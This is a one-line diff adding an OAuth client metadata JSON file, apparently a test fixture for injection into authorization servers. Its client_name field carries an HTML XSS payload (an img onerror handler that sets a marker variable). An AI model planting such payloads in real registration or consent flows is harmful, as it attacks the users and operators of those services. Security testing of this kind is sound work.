@@ -1,0 +1,1 @@
+{"client_name": "<img src=x onerror=\"window.__xss=1\">", "redirect_uris": ["http://localhost:9999/cb"], "grant_types": ["authorization_code"], "response_types": ["code"], "token_endpoint_auth_method": "none", "client_id": "https://raw.githubusercontent.com/manusiax-hunt-b/cimd-test/main/inj_name.json"}
